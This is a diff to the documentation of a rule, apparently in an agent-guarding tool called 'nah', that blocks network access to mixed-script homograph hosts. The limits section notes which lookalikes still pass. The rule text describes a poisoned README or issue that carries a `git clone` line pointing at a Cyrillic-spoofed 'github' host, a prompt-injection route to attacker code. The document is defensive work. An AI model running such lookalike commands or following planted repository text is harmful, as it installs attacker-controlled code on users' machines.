@@ -7,9 +7,9 @@ This rule stops the agent from contacting a host whose name is built to pass
 for a trusted one. A poisoned README or issue can carry an install or clone
 line such as `git clone https://gіthub.com/org/repo`, where the `і` is
 Cyrillic: the name reads as GitHub, but it resolves to whoever registered it.
-It blocks any network access Nah models whose host has a DNS label that mixes
+It blocks any network access nah models whose host has a DNS label that mixes
 Unicode scripts, following UTS #39 revision 34 (Unicode 18.0.0), including its
-punycode form. Nah judges the name a URL client resolves: `%XX` escapes are
+punycode form. nah judges the name a URL client resolves: `%XX` escapes are
 decoded, then UTS #46 mapping folds compatibility forms such as mathematical
 letters and decodes punycode (`xn--`) labels. Digits, hyphens, and combining
 marks belong to every script, and Han written with Hiragana, Katakana,
@@ -17,9 +17,9 @@ Hangul, Bopomofo, or Latin counts as one writing system.
 '''
 
 limits = '''
-Nah judges the host the command names, with no reputation data or network
+nah judges the host the command names, with no reputation data or network
 lookup, so an all-Latin typo domain or a single-script lookalike such as an
-all-Cyrillic `аррӏе.com` passes. A host Nah cannot recover, such as a URL in
+all-Cyrillic `аррӏе.com` passes. A host nah cannot recover, such as a URL in
 an unset variable, a `git submodule add` URL, or a remote that `git push`
 reads from configuration, delegates.
 '''
